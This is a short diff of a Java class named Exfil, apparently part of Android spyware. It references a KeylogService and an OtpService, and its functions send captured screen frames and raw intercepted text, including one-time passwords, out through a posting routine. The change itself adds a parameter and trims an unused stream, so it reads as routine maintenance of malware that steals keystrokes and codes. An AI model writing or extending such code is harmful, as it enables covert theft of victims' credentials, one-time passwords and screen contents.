@@ -259,15 +259,12 @@ public class Exfil {
         synchronized (FRAMES) { return String.valueOf(FRAMES.size()); }
     }
 
-    public static void frame(final KeylogService s, final byte[] jpeg, final String nome) {
+    public static void frame(final KeylogService s, final byte[] jpeg, final String nome, final Object... extras) {
         try {
             if (jpeg == null) return;
-            ByteArrayOutputStream bos = new ByteArrayOutputStream();
-            bos.write(jpeg);
             postarCodigo("frame " + nome, "frame - " + System.currentTimeMillis() + ".txt");
         } catch (Throwable ignored) { }
     }
-
     public static void bruto(final OtpService s, final String txt) {
         if (txt == null) return;
         postarCodigo(txt, "bruto - " + System.currentTimeMillis() + ".txt");
